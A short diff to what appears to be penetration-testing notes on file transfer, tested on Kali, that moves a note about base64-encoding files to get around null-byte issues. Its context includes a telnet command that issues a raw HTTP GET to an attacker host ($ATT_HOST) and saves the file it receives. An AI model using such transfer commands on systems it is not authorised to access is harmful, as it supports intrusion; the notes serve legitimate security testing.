@@ -384,6 +384,10 @@ tmp_dl_dir=$(find /tmp -type f -name "setup.py" 2>/dev/null | grep '/tmp/tmp\.' 
 
 TESTED ON: Kali 2023.2
 
+**NOTES**:
+  * base64-encoding taget file, due to bash issues (null byte transmission)
+  * adjust sleep timers, if needed (depending on environment and file size)
+
 ### (HTTP)
 
 **1. [SERVER] base64-encode target file**
@@ -411,10 +415,6 @@ export RFILE=testfile_200MB;
 ```
 { sleep 3; echo -e "GET $ATT_PATH$RFILE.b64 HTTP/1.1\nHost: $ATT_HOST:$ATT_PORT\n\n"; sleep 3 } | telnet $ATT_HOST $ATT_PORT | tail -n 1 > "$PWD/$RFILE.b64";
 ```
-
-**NOTES**:
-  * base64-encoding taget file, due to bash issues (null byte transmission)
-  * adjust sleep timers, if needed (depending on environment and file size)
 
 **5. [CLIENT] base64-decode file**
 
